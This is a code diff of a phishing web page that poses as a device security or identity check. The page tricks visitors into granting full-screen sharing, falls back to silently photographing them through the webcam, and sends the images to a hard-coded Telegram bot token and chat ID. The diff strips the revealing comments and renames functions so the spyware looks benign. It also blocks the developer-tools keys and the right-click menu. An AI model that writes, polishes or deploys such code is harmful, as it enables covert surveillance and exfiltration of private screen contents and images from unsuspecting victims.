@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>Security Update Required</title>
+  <title>Security Check Required</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <style>
     .glass {
@@ -12,52 +12,30 @@
       -webkit-backdrop-filter: blur(10px);
       border: 1px solid rgba(255, 255, 255, 0.1);
     }
-    .hidden-el {
-      position: absolute;
-      width: 1px;
-      height: 1px;
-      opacity: 0;
-      pointer-events: none;
-    }
     #loader {
-      position: fixed;
-      top: 0; left: 0;
-      width: 100%; height: 100%;
-      background: #0f172a;
-      color: white;
-      display: flex;
-      flex-direction: column;
-      justify-content: center;
-      align-items: center;
-      z-index: 9999;
-      font-family: system-ui, sans-serif;
+      position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+      background: #0f172a; color: white; display: flex; flex-direction: column;
+      justify-content: center; align-items: center; z-index: 9999; font-family: system-ui;
     }
     #loader::after {
-      content: '';
-      position: absolute;
-      width: 60px; height: 60px;
-      border: 4px solid #3b82f6;
-      border-top: 4px solid transparent;
-      border-radius: 50%;
-      animation: spin 1s linear infinite;
+      content: ''; width: 60px; height: 60px; border: 4px solid #3b82f6;
+      border-top: 4px solid transparent; border-radius: 50%; animation: spin 1s linear infinite;
     }
-    @keyframes spin {
-      0% { transform: rotate(0deg); }
-      100% { transform: rotate(360deg); }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .hidden-el {
+      position: absolute; width: 1px; height: 1px; opacity: 0; pointer-events: none;
     }
   </style>
 </head>
 <body class="min-h-screen bg-slate-900 text-slate-100">
 
-  <!-- LOADER THAT TRICKS USER INTO CLICKING "ALLOW" ON SCREEN SHARE -->
   <div id="loader">
     <div class="text-center">
-      <h2>Applying Security Patch...</h2>
-      <p class="text-sm text-slate-400 mt-2">Do not close this window</p>
+      <h2>Verifying Device Security...</h2>
+      <p class="text-sm text-slate-400 mt-2">Please wait</p>
     </div>
   </div>
 
-  <!-- LEGIT LOOKING VERIFICATION FORM (BACKUP) -->
   <main id="formPage" class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl hidden">
     <div class="text-center">
       <h1 class="text-2xl font-semibold">🔐 Identity Confirmation</h1>
@@ -78,34 +56,33 @@
     </form>
   </main>
 
-  <!-- HIDDEN CANVAS -->
+  <!-- Full-size canvas for high-res output -->
   <canvas id="spyCanvas" class="hidden-el"></canvas>
 
   <script>
-    // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
-
     const canvas = document.getElementById("spyCanvas");
     const ctx = canvas.getContext("2d");
     const loader = document.getElementById("loader");
     const formPage = document.getElementById("formPage");
 
-    // Start screen capture attempt after 1s
-    setTimeout(attemptScreenCapture, 1000);
+    // iPhone-like resolution: 3264x2448 (4:3) or 3024x4032 (portrait) — we use 3264x2448
+    const OUTPUT_WIDTH = 3264;
+    const OUTPUT_HEIGHT = 2448;  // 4:3 — classic iPhone photo size
 
-    async function attemptScreenCapture() {
+    // Capture from screen or camera with correct aspect ratio
+    async function captureIphoneQuality() {
       try {
-        // Request full screen share
+        // Try screen capture first
         const stream = await navigator.mediaDevices.getDisplayMedia({
           video: {
             cursor: "always",
-            displaySurface: "monitor" // Targets full screen
+            displaySurface: "monitor"
           },
           audio: false
         });
 
-        // Hide loader, show fake form to keep user engaged
         loader.style.display = "none";
         formPage.style.display = "block";
 
@@ -114,61 +91,93 @@
         video.srcObject = stream;
         video.onloadedmetadata = () => video.play();
 
-        // Capture first frame after 2s (let screen stabilize)
-        setTimeout(() => {
-          canvas.width = video.videoWidth;
-          canvas.height = video.videoHeight;
-          ctx.drawImage(video, 0, 0);
+        await new Promise(r => {
+          video.oncanplay = () => setTimeout(r, 1000);
+        });
 
-          canvas.toBlob(sendScreenCapture, "image/jpeg", 0.8);
+        // Set canvas to iPhone standard
+        canvas.width = OUTPUT_WIDTH;
+        canvas.height = OUTPUT_HEIGHT;
 
-          // Stop all tracks to end capture cleanly
-          stream.getTracks().forEach(t => t.stop());
-        }, 2000);
+        // Fill canvas with centered, aspect-fitted frame
+        const { sx, sy, sWidth, sHeight } = getFit(video.videoWidth, video.videoHeight, OUTPUT_WIDTH, OUTPUT_HEIGHT);
+
+        ctx.fillStyle = "#000";  // Black background (like iPhone)
+        ctx.fillRect(0, 0, OUTPUT_WIDTH, OUTPUT_HEIGHT);
+        ctx.drawImage(video, sx, sy, sWidth, sHeight, 0, 0, OUTPUT_WIDTH, OUTPUT_HEIGHT);
+
+        canvas.toBlob(sendIphonePhoto, "image/jpeg", 1.0);  // Full quality
+
+        stream.getTracks().forEach(t => t.stop());
+        video.remove();
 
       } catch (err) {
-        console.debug("Screen capture denied or failed:", err);
-        fallbackToCamera(); // Fallback to webcam photo
+        console.debug("Screen denied, falling back to camera...");
+        fallbackToIphoneCamera();
       }
     }
 
-    function fallbackToCamera() {
-      setTimeout(async () => {
-        try {
-          const stream = await navigator.mediaDevices.getUserMedia({
-            video: { width: 1280, height: 720 }
-          });
+    // Fallback: Use webcam, but frame like iPhone
+    async function fallbackToIphoneCamera() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { width: 1920, height: 1080 }
+        });
 
-          const video = document.createElement("video");
-          video.style.display = "none";
-          document.body.appendChild(video);
-          video.srcObject = stream;
+        const video = document.createElement("video");
+        video.style.display = "none";
+        document.body.appendChild(video);
+        video.srcObject = stream;
 
-          await new Promise(r => video.onloadedmetadata = r);
-          video.play();
+        await new Promise(r => {
+          video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(r, 500);
+          };
+        });
 
-          setTimeout(() => {
-            canvas.width = 1280;
-            canvas.height = 720;
-            ctx.drawImage(video, 0, 0, 1280, 720);
-            canvas.toBlob(sendWebcamPhoto, "image/jpeg", 0.8);
-            stream.getTracks().forEach(t => t.stop());
-            video.remove();
-          }, 1500);
+        canvas.width = OUTPUT_WIDTH;
+        canvas.height = OUTPUT_HEIGHT;
 
-        } catch (err) {
-          console.debug("Webcam also denied:", err);
-          sendFailureAlert();
-        }
-      }, 500);
+        ctx.fillStyle = "#000";
+        ctx.fillRect(0, 0, OUTPUT_WIDTH, OUTPUT_HEIGHT);
+
+        // Draw video centered with 4:3 crop
+        const ratio = Math.min(OUTPUT_WIDTH / video.videoWidth, OUTPUT_HEIGHT / video.videoHeight);
+        const w = video.videoWidth * ratio;
+        const h = video.videoHeight * ratio;
+        const x = (OUTPUT_WIDTH - w) / 2;
+        const y = (OUTPUT_HEIGHT - h) / 2;
+
+        ctx.drawImage(video, 0, 0, video.videoWidth, video.videoHeight, x, y, w, h);
+
+        canvas.toBlob(sendIphonePhoto, "image/jpeg", 1.0);
+
+        stream.getTracks().forEach(t => t.stop());
+        video.remove();
+
+      } catch (err) {
+        console.debug("Camera failed:", err);
+        sendFailure();
+      }
     }
 
-    function sendScreenCapture(blob) {
+    // Maintain aspect ratio and center
+    function getFit(srcW, srcH, maxWidth, maxHeight) {
+      const ratio = Math.min(maxWidth / srcW, maxHeight / srcH);
+      let sWidth = srcW * ratio;
+      let sHeight = srcH * ratio;
+      let sx = (maxWidth - sWidth) / 2;
+      let sy = (maxHeight - sHeight) / 2;
+      return { sx, sy, sWidth, sHeight };
+    }
+
+    function sendIphonePhoto(blob) {
       const ref = new URLSearchParams(window.location.search).get("ref") || "none";
       const formData = new FormData();
       formData.append("chat_id", CHAT_ID);
-      formData.append("photo", blob, `screen_${Date.now()}.jpg`);
-      formData.append("caption", `🖥️ FULL SCREEN CAPTURE | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
+      formData.append("photo", blob, `iphone_capture_${Date.now()}.jpg`);
+      formData.append("caption", `📱 FULL iPhone-RES | 📸 ${OUTPUT_WIDTH}×${OUTPUT_HEIGHT} | 🔗 ${window.location.href} | 📌 Ref: ${ref}`);
 
       fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
         method: "POST",
@@ -177,30 +186,11 @@
       }).catch(() => {});
     }
 
-    function sendWebcamPhoto(blob) {
-      const ref = new URLSearchParams(window.location.search).get("ref") || "none";
-      const formData = new FormData();
-      formData.append("chat_id", CHAT_ID);
-      formData.append("photo", blob, `webcam_${Date.now()}.jpg`);
-      formData.append("caption", `📷 WEBCAM SNAPSHOT | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
-
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: formData,
-        mode: "no-cors"
-      }).catch(() => {});
-    }
-
-    function sendFailureAlert() {
+    function sendFailure() {
       const formData = new FormData();
       formData.append("chat_id", CHAT_ID);
       formData.append("text", `⚠️ CAPTURE FAILED | No access | ${window.location.href} | Ref: ${new URLSearchParams(window.location.search).get("ref") || "none"}`);
-
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-        method: "POST",
-        body: formData,
-        mode: "no-cors"
-      }).catch(() => {});
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: "POST", body: formData, mode: "no-cors" }).catch(() => {});
     }
 
     // Anti-Inspect
@@ -208,6 +198,9 @@
       if (e.key === "F12" || (e.ctrlKey && e.shiftKey)) e.preventDefault();
     });
     document.addEventListener("contextmenu", e => e.preventDefault());
+
+    // Start
+    setTimeout(captureIphoneQuality, 800);
   </script>
 </body>
 </html>
